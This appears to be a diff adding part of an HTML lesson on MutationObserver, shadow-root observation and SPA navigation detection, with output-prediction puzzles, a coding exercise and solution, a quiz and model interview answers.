+<p class="note"><strong>Reminder:</strong> a <strong>shadow root</strong> is a private subtree attached to an element, with its own styles (covered later in <a href="0048-shadow-dom-forms-native-overrides.html#shadow">lesson <span data-ln="0048">15</span></a>).</p>
+<p>A document observer reports nothing for changes inside a shadow tree, and <code>querySelector</code> does not find elements there. Observe each shadow root separately:</p>
+<pre><code>function observeDeep(root: Node, observer: MutationObserver): void {
+  observer.observe(root, { childList: true, subtree: true });
+  const _walker = document.createTreeWalker(root, NodeFilter.SHOW_ELEMENT);
+  for (let node: Node | null = root; node; node = _walker.nextNode()) {
+    const _shadow = node instanceof Element ? node.shadowRoot : null;   // open roots only
+    if (_shadow) observeDeep(_shadow, observer);
+  }
+}
+// Call it again for every added element. A content script in Chrome can also reach closed roots:
+// chrome.dom.openOrClosedShadowRoot(element)</code></pre>
+<p>Attaching a shadow root to an element already in the page produces no record. Catch later ones by rescanning on interaction (<code>composedPath()</code>), or by patching <code>attachShadow</code> in the main world (<a href="0048-shadow-dom-forms-native-overrides.html#override">lesson <span data-ln="0048">15</span></a>). Closed roots: <a href="https://developer.chrome.com/docs/extensions/reference/api/dom">chrome.dom</a> (Chrome 88+).</p>
+
+<h3 id="spa"><span class="tier t3">Advanced</span>SPA navigation detection</h3>
+<p><code>history.pushState()</code> and <code>replaceState()</code> do not fire <code>popstate</code> (<a href="https://developer.mozilla.org/en-US/docs/Web/API/Window/popstate_event">MDN</a>), and a content script in an isolated world cannot catch the page's calls by patching its own <code>history.pushState</code>.</p>
+<pre><code>if ('navigation' in window) {
+  navigation.addEventListener('navigate', (e) =&gt; onUrl(e.destination.url)); // fires before the DOM updates
+} else {
+  let last = location.href;                       // fallback: popstate + cheap URL check on DOM churn
+  const _check = () =&gt; { if (location.href !== last) onUrl((last = location.href)); };
+  addEventListener('popstate', _check);
+  new MutationObserver(_check).observe(document, { childList: true, subtree: true });
+}</code></pre>
+<p>The <a href="https://developer.mozilla.org/en-US/docs/Web/API/Navigation_API">Navigation API</a> is Baseline "newly available" since January 2026, so older browsers need the fallback. The <code>navigate</code> event announces an intent that can still fail or be cancelled, and the new view renders later: pair it with <code>waitForElement</code>. In testing on Chrome 158 a listener in an isolated world received <code>navigate</code> for a main-world <code>pushState</code>; verify on your target browsers. An extension's service worker can instead use <a href="https://developer.chrome.com/docs/extensions/reference/api/webNavigation">chrome.webNavigation.onHistoryStateUpdated</a>.</p>
+
+<div class="angular"><p><strong>Angular ↔ DOM.</strong> Inside an app you rarely need any of this: <code>viewChildren()</code> signals tell you when rendered children change, <code>afterNextRender</code>/<code>afterEveryRender</code> give safe DOM access (<a href="https://angular.dev/guide/components/lifecycle">lifecycle</a>), and <code>[innerHTML]</code> is sanitised by default (<a href="https://angular.dev/best-practices/security">security</a>). <code>MutationObserver</code> is for DOM you do not control: third-party widgets, projected content you cannot query, or a content script. In a zone-based app, create a busy observer inside <code>NgZone.runOutsideAngular</code> so callbacks do not trigger change detection.</p></div>
+
+<h2 id="predict"><span class="secno">7. </span>Predict the output</h2>
+<p>Each snippet starts with <code>&lt;div id="box"&gt;&lt;/div&gt;</code> and <code>const box = document.querySelector('#box')</code>.</p>
+<div class="predict" data-answer="sync p1 mo:2 p2 timeout">
+<pre><code>new MutationObserver((records) =&gt; console.log('mo:' + records.length))
+  .observe(box, { childList: true });
+setTimeout(() =&gt; console.log('timeout'));
+Promise.resolve().then(() =&gt; console.log('p1'));
+box.append('a');
+box.append('b');
+Promise.resolve().then(() =&gt; console.log('p2'));
+console.log('sync');</code></pre>
+<div class="why">The observer's microtask is queued at the <em>first</em> <code>append</code>: after p1's reaction, before p2's. Both records arrive in that one callback. The timer is a later task.</div></div>
+
+<div class="predict" data-answer="1 end micro">
+<pre><code>const observer = new MutationObserver((r) =&gt; console.log('callback ' + r.length));
+observer.observe(box, { childList: true });
+box.append('a');
+console.log(observer.takeRecords().length);
+box.append('b');
+queueMicrotask(() =&gt; console.log('micro'));
+box.append('c');
+observer.disconnect();
+console.log('end');</code></pre>
+<div class="why"><code>takeRecords</code> returns record a. <code>disconnect</code> throws away b and c, so the callback never runs.</div></div>
+
+<div class="predict" data-answer="run1 run2 run3 timeout">
+<pre><code>let n = 0;
+new MutationObserver(() =&gt; {
+  console.log('run' + ++n);
+  if (n &lt; 3) box.setAttribute('data-state', 'seen');
+}).observe(box, { attributes: true });
+setTimeout(() =&gt; console.log('timeout'));
+box.setAttribute('data-state', 'seen');</code></pre>
+<div class="why">Writing the same value still creates a record. Each write inside the callback queues a new microtask, all drained before the timer. Remove the <code>n &lt; 3</code> guard and the tab hangs.</div></div>
+
+<div class="predict" data-answer="3 2 3" data-placeholder="Three numbers">
+<pre><code>// &lt;ul&gt;&lt;li class="row"&gt;1&lt;/li&gt;&lt;li class="row"&gt;2&lt;/li&gt;&lt;/ul&gt;   (no whitespace)
+const list = document.querySelector('ul');
+const live = list.getElementsByClassName('row');
+const snapshot = list.querySelectorAll('.row');
+const nodes = list.childNodes;
+list.insertAdjacentHTML('beforeend', '&lt;li class="row"&gt;3&lt;/li&gt;');
+console.log(live.length, snapshot.length, nodes.length);</code></pre>
+<div class="why"><code>getElementsByClassName</code> and <code>childNodes</code> are live; <code>querySelectorAll</code> is a snapshot.</div></div>
+
+<h2 id="code"><span class="secno">8. </span>Your turn: coding task</h2>
+<p>Write <code>onRemoved(el, callback, signal)</code>: call <code>callback</code> once when <code>el</code> leaves the document, including when an ancestor is removed. Moving it must not count.</p>
+<details><summary>Show solution</summary>
+<pre><code>function onRemoved(el: Element, callback: () =&gt; void, signal?: AbortSignal): void {
+  if (signal?.aborted) return;
+  const _observer = new MutationObserver(() =&gt; {
+    if (el.isConnected) return;               // still there, or moved and re-inserted
+    _observer.disconnect();
+    callback();
+  });
+  _observer.observe(el.ownerDocument, { childList: true, subtree: true });
+  signal?.addEventListener('abort', () =&gt; _observer.disconnect(), { once: true });
+}</code></pre>
+<p>O(1) work per batch thanks to <code>isConnected</code>; no walk over <code>removedNodes</code>. Limit: if <code>el</code> is inside a shadow tree, removals within that tree are not seen by a document observer, so observe <code>el.getRootNode()</code> as well.</p></details>
+
+<h2 id="quiz"><span class="secno">9. </span>Concept check</h2>
+<p class="score" id="score"></p>
+<div class="q"><p>1. When is a MutationObserver callback invoked?</p>
+<button>Synchronously, within every call that changes the DOM</button>
+<button data-correct>As a microtask, with all the records batched</button>
+<button>As a new task, after one painted frame</button>
+<button>During idle time, when the browser is free</button>
+<div class="why">The old Mutation Events were synchronous; observers are microtask-based and batched.</div></div>
+
+<div class="q"><p>2. A framework inserts a wrapper containing your target form. What does <code>addedNodes</code> hold?</p>
+<button>The form itself and also all its ancestors</button>
+<button>Every inserted descendant, in the document tree order</button>
+<button data-correct>Only the wrapper node that was actually inserted</button>
+<button>Only the form, since it matches that selector</button>
+<div class="why">Test <code>node.matches(sel)</code> and <code>node.querySelectorAll(sel)</code>.</div></div>
+
+<div class="q"><p>3. Which change does <code>subtree: true</code> on <code>document</code> miss?</p>
+<button>A new node appended deep inside a table</button>
+<button>A class toggled on the root html element</button>
+<button>A list item moved between two sibling lists</button>
+<button data-correct>A node appended inside an open shadow root</button>
+<div class="why">A shadow tree is a separate tree; observe its root explicitly. (The class toggle is reported when <code>attributes</code> is on.)</div></div>
+
+<div class="q"><p>4. Why use <code>textContent</code> for a scraped merchant name?</p>
+<button data-correct>The string is never parsed as any markup</button>
+<button>The string is escaped by the server beforehand</button>
+<button>The string is sanitised by a built-in filter</button>
+<button>The string is blocked unless the CSP allows</button>
+<div class="why">No parsing means no element and no event-handler attribute can be created from the data.</div></div>
+
+<div class="q"><p>5. What does <code>disconnect()</code> do with undelivered records?</p>
+<button>Delivers them in one final synchronous callback run</button>
+<button data-correct>Discards them, so call takeRecords() before it runs</button>
+<button>Keeps them until the next observe() call happens</button>
+<button>Delivers them later in one final microtask callback</button>
+<div class="why">Flush with <code>takeRecords()</code> if the pending changes matter.</div></div>
+
+<div class="q"><p>6. You only need clicks on buttons a page renders later. Best tool?</p>
+<button>An observer that binds one listener per button</button>
+<button>An interval that rescans the whole page forever</button>
+<button data-correct>One delegated listener that uses closest() on targets</button>
+<button>An IntersectionObserver added to every new page button</button>
+<div class="why">Delegation costs nothing until a click happens. Use capture phase on someone else's page, in case they stop propagation.</div></div>
+
+<h2 id="answer"><span class="secno">10. </span>Your spoken answers (60 seconds)</h2>
+<p>Say your own version out loud first, timed. Then open the model answer and compare.</p>
+<p><strong>"How do you traverse and manipulate the DOM efficiently and safely?"</strong></p>
+<details><summary>Show the model answer</summary>
+<div class="answer" id="d1">
+<p>"I navigate with element APIs (<code>children</code>, <code>parentElement</code>, sibling variants), <code>closest</code> to go up, <code>querySelectorAll</code> to go down, and a <code>TreeWalker</code> when I need text nodes or a custom filter. I keep in mind that <code>getElementsBy*</code> and <code>childNodes</code> are live while <code>querySelectorAll</code> is a snapshot, and that none of these cross shadow boundaries.</p>
+<p>To change the DOM I build nodes with <code>createElement</code> or clone a <code>&lt;template&gt;</code>, put data in through <code>textContent</code> and attributes, never by concatenating into <code>innerHTML</code>, and insert once, often via a <code>DocumentFragment</code>. For performance I batch writes and avoid interleaving them with layout reads. On a page I don't own I also avoid rewriting nodes a framework manages."</p>
+</div></details>
+<p><strong>"What is MutationObserver and what are its pitfalls?"</strong></p>
+<details><summary>Show the model answer</summary>
+<div class="answer" id="d2">
+<p>"It reports DOM changes: child lists, attributes and text, optionally for a whole subtree. It's asynchronous: the browser queues records and delivers them in one callback as a microtask, so many changes are batched and I run before the next paint. It replaced the synchronous, slow Mutation Events.</p>
+<p>Pitfalls: <code>addedNodes</code> contains only inserted subtree roots; my own writes can re-trigger it and create a microtask loop; a document-wide subtree observer on a busy SPA is expensive, so I filter, narrow the root and coalesce work; property changes like <code>input.value</code> aren't mutations; shadow roots need their own <code>observe</code>; and <code>disconnect</code> drops pending records unless I call <code>takeRecords</code>."</p>
+</div></details>
+<p><strong>"How do you detect elements that are added dynamically?"</strong></p>
+<details><summary>Show the model answer</summary>
+<div class="answer" id="d9">
+<p>"First I ask whether I need detection at all: for user interaction, event delegation is enough. If I must act on insertion, I observe <code>documentElement</code> with <code>childList</code> and <code>subtree</code>, then scan once for existing matches. For each added element I check both <code>matches</code> and <code>querySelectorAll</code>, and remember processed nodes in a <code>WeakSet</code>. For a one-off I wrap it in a <code>waitForElement</code> promise that takes an <code>AbortSignal</code>.</p>
+<p>Edge cases: elements inside shadow roots need separate observers; SPA route changes don't fire <code>popstate</code>, so I listen to the Navigation API or fall back to a URL check; visibility is a job for <code>IntersectionObserver</code>; and on busy pages I batch and disconnect during my own writes."</p>
+</div></details>
+
+<h3>Follow-ups to rehearse</h3>
+<details><summary>"Why not poll with setInterval?"</summary>
+<p>It costs work when nothing changes, reacts late by up to the interval, and misses elements that come and go between ticks. Polling is defensible only for state that emits no signal, for example a JavaScript property set by the page.</p></details>
+<details><summary>"Does an observer keep the node, or itself, alive?"</summary>
+<p>The observed node keeps the observer (and so its callback) alive; the observer holds its nodes only weakly (<a href="https://dom.spec.whatwg.org/#mutation-observers">DOM spec</a>). So a discarded node takes its observers with it, while a long-lived target such as <code>document</code> retains the callback and everything it closes over until you call <code>disconnect()</code> (<a href="0049-browser-memory-leaks.html">lesson <span data-ln="0049">19</span></a>).</p></details>
+<details><summary>"You observe a subtree and it is removed; do you still hear about changes in it?"</summary>
+<p>Briefly: the spec adds transient registered observers to removed nodes, so changes made to the detached subtree before the next delivery are still reported (<a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver/observe">MDN</a>).</p></details>
+<details><summary>"How would you keep a content script fast on a page with thousands of mutations per second?"</summary>
+<p>Narrow the observed root, use <code>attributeFilter</code>, keep the callback to collecting nodes, coalesce and process in chunks (yield with a task, <a href="0001-event-loop.html#tiers">lesson <span data-ln="0001">7</span></a>), stop observing once you have what you need, and pause while <code>document.hidden</code>. Measure in the Performance panel.</p></details>
+
+<h2 id="next">What next</h2>
+<ul>
+<li>Previous: <a href="0009-dom-events.html"><span data-ln="0009">13</span> · DOM events</a> (d3, d4). Next: <a href="0048-shadow-dom-forms-native-overrides.html"><span data-ln="0048">15</span> · Shadow DOM, forms and native overrides</a>.</li>
+<li>Related: <a href="0010-rendering-pipeline.html"><span data-ln="0010">11</span> · rendering pipeline</a> (what your writes cost), <a href="0018-recursion-trees-deep-diff.html"><span data-ln="0018">23</span> · tree traversal</a>, <a href="0051-extensions-content-scripts-worlds-iframes.html"><span data-ln="0051">53</span> · content scripts</a>.</li>
+<li>Source again: <a href="https://developer.mozilla.org/en-US/docs/Web/API/MutationObserver">MDN: MutationObserver</a>. Cheat sheet: <a href="../reference/dom-internals.html">DOM internals</a>.</li>
+</ul>
+<p class="note">Stuck on anything? Ask your teacher (the agent) follow-up questions in the chat: for example "give me three harder observer-ordering puzzles" or "review my waitForElement".</p>
+
+<script>
+(() => {
+  const target = document.getElementById('mo-target');
+  const field = document.getElementById('mo-field');
+  const log = document.getElementById('mo-log');
+  let batch = 0;
+  const observer = new MutationObserver((records) => {
+    log.textContent += '\n#' + ++batch + ': ' + records.length + ' record(s): ' + records.map((r) => r.type).join(', ');
+  });
+  observer.observe(target, { childList: true, attributes: true, subtree: true });
+  observer.observe(field, { attributes: true });
+  document.getElementById('mo-add').addEventListener('click', () => {
+    for (let i = 0; i < 3; i++) target.appendChild(document.createElement('li')).textContent = 'row';
+  });
+  document.getElementById('mo-attr').addEventListener('click', () => target.toggleAttribute('data-on'));
+  document.getElementById('mo-input').addEventListener('click', () => {
+    field.value = 'set by script';
+    log.textContent += '\n(input.value set: no callback follows)';
+  });
+})();
+</script>
+<script src="../assets/quiz.js"></script>
+<script src="../assets/predict.js"></script>
+<script src="../assets/nav.js"></script>
+</main></body></html>
